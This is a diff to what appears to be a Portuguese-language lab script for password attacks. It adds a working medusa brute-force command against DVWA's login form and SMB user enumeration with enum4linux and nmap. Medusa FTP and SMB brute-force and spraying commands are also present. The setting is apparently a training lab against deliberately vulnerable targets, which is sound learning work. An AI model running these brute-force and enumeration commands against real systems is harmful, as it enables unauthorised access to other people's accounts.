@@ -15,8 +15,9 @@ echo "[+] Cenário 1: Força Bruta em FTP"
 medusa -h ${TARGET_IP} -U ${USERS} -P ${PASSWORDS} -M ftp -t 4
 
 echo "[+] Cenário 2: Força Bruta em Formulário Web (DVWA)"
-# Exemplo com medusa para HTTP POST (ajuste os parâmetros conforme o formulário do DVWA)
-# medusa -h ${TARGET_IP} -U ${USERS} -P ${PASSWORDS} -M http -m URL:"/dvwa/vulnerabilities/brute/" -m Form:"username=^USER^&password=^PASS^&Login=Login"
+medusa -h ${TARGET_IP} -U ${USERS} -P ${PASSWORDS} -M web-form -m FORM:"dvwa/vulnerabilities/brute/?username=^USER^&password=^PASS^&Login=Login" -m DENY-SIGNAL:"Username and/or password incorrect." -m FORM-METHOD:GET -m COOKIE:"PHPSESSID=<SEU_PHPSESSID>; security=low"
 
 echo "[+] Cenário 3: Password Spraying / Força Bruta em SMB"
+enum4linux -U ${TARGET_IP}
+nmap -p 445 --script smb-enum-users ${TARGET_IP}
 medusa -h ${TARGET_IP} -U ${USERS} -P ${PASSWORDS} -M smbnt -t 4
